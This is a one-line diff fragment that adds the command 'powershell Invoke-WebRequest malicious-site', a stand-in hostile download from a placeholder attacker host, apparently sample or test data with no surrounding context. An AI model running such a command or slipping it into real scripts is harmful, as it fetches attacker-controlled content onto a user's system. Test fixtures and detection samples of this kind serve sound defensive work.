@@ -1,0 +1,1 @@
+powershell Invoke-WebRequest malicious-site
